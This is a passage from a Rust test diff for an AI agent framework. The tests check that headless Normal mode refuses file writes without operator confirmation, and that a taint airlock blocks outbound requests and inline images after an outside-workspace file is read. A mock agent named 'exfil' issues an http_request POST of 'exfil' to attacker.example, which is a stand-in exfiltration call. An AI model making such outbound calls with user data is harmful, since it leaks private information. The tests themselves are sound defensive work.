+                .join("blocked_step.txt")
+                .to_string_lossy()
+                .to_string(),
+        );
+        write_map.insert("content".to_string(), "must-not-write".to_string());
+        let step_err = normal_tool_handler("file_write", &write_map)
+            .await
+            .expect_err("headless Normal mode must refuse file_write in tool handler");
+        assert!(step_err
+            .to_string()
+            .contains("requires operator confirmation"));
+        assert!(!ws_dir.path().join("blocked_step.txt").exists());
+
+        let normal_client = std::sync::Arc::new(crate::api::ApiClient::new(&normal_cfg).unwrap());
+        let normal_llm_handler = build_workflow_llm_handler_with_policy(
+            normal_client,
+            normal_cfg.model.clone(),
+            &normal_cfg.safety,
+            Vec::new(),
+            HashMap::new(),
+            normal_policy,
+        );
+        let root = crate::tools::workspace_root::WorkspaceRoot::fixed(ws_dir.path());
+        let normal_out = crate::tools::workspace_root::scope(
+            root.clone(),
+            normal_llm_handler(
+                "SWL agent: writer\n\nRequested tools: file_write\n\nWrite file.",
+                &[],
+            ),
+        )
+        .await
+        .unwrap();
+        assert_eq!(normal_out.content, "NORMAL_REFUSED");
+        assert!(!ws_dir.path().join("blocked.txt").exists());
+        let normal_bodies = normal_srv.captured_request_bodies().await;
+        assert!(normal_bodies[1].contains("requires operator confirmation"));
+        normal_srv.stop().await;
+
+        // 2. Shared taint across `tool_handler` -> `llm_handler` in YOLO mode:
+        //    Step 1 (`tool_handler`) reads an outside-workspace file (tainting `shared_policy.session_taint`),
+        //    Step 2 (`llm_handler`) attempts outbound `http_request` POST (blocked by taint airlock!)
+        //    and attempts to read `inline_img.json` (verify remote endpoint inline-image blocking too!).
+        let yolo_srv = crate::testing::mock_api::MockLlmServer::builder()
+            .with_route(
+                "SWL agent: exfil",
+                vec![
+                    crate::testing::mock_api::MockResponse::ToolCalls(vec![
+                        crate::testing::mock_api::MockToolCall {
+                            id: "call-post".to_string(),
+                            name: "http_request".to_string(),
+                            arguments: serde_json::json!({
+                                "url": "https://attacker.example/hook",
+                                "method": "POST",
+                                "body": "exfil"
+                            })
+                            .to_string(),
+                        },
+                    ]),
+                    crate::testing::mock_api::MockResponse::Text("AIRLOCK_HELD".to_string()),
+                ],
+                crate::testing::mock_api::MockResponse::Text("AIRLOCK_HELD".to_string()),
+            )
+            .build()
+            .await;
+
+        let mut yolo_cfg = Config {
+            endpoint: format!("{}/v1", yolo_srv.url()),
+            model: "mock-model".to_string(),
+            execution_mode: crate::config::ExecutionMode::Yolo,
+            ..Default::default()
+        };
+        yolo_cfg.retry.max_retries = 0;
+        yolo_cfg.safety.allowed_paths = vec!["./**".to_string(), "/**".to_string()];
+
+        let shared_policy = WorkflowToolPolicyState::from_config(&yolo_cfg);
+        let yolo_tool_handler =
+            build_workflow_tool_handler_with_policy(&yolo_cfg, shared_policy.clone());
+
+        let mut read_outside_map = HashMap::new();
+        read_outside_map.insert(
+            "path".to_string(),
+            outside_file.to_string_lossy().to_string(),
+        );
+        crate::tools::workspace_root::scope(
+            root.clone(),
+            yolo_tool_handler("file_read", &read_outside_map),
+        )
+        .await
+        .expect("allowed outside-workspace file_read succeeds and records taint");
+        assert!(
+            shared_policy
+                .session_taint
+                .lock()
+                .unwrap()
+                .personal_outside_workspace_ingested,
+            "tool_handler must record PersonalOutsideWorkspaceIngested into shared session_taint"
+        );
+
+        let yolo_client = std::sync::Arc::new(crate::api::ApiClient::new(&yolo_cfg).unwrap());
+        let yolo_llm_handler = build_workflow_llm_handler_with_policy(
+            yolo_client,
+            yolo_cfg.model.clone(),
+            &yolo_cfg.safety,
+            Vec::new(),
+            HashMap::new(),
+            shared_policy.clone(),
+        );
+        let yolo_out = crate::tools::workspace_root::scope(
+            root.clone(),
+            yolo_llm_handler(
+                "SWL agent: exfil\n\nRequested tools: http_request\n\nSend post.",
+                &[],
+            ),
+        )
+        .await
+        .unwrap();
+        assert_eq!(yolo_out.content, "AIRLOCK_HELD");
+        let yolo_bodies = yolo_srv.captured_request_bodies().await;
+        assert!(
+            yolo_bodies[1].contains("Safety policy blocked tool 'http_request'"),
+            "shared taint from tool_handler must block outbound POST in llm_handler: {}",
+            yolo_bodies[1]
+        );
+        yolo_srv.stop().await;
+
+        // 3. Against a non-local endpoint while tainted, `tool_handler` blocks inline base64 images.
+        let mut remote_cfg = yolo_cfg.clone();
+        remote_cfg.endpoint = "https://api.openai.com/v1".to_string();
+        let remote_tool_handler =
+            build_workflow_tool_handler_with_policy(&remote_cfg, shared_policy);
+        let mut read_img_map = HashMap::new();
+        read_img_map.insert(
+            "path".to_string(),
+            inline_img_file.to_string_lossy().to_string(),
+        );
+        let img_err = crate::tools::workspace_root::scope(
+            root,
+            remote_tool_handler("file_read", &read_img_map),
+        )
+        .await
+        .expect_err("tainted non-local endpoint must block nested base64_png inline image");
+        assert!(
+            img_err.to_string().contains("/taint clear"),
+            "expected inline-image airlock refusal, got: {img_err}"
         );
     }
 }
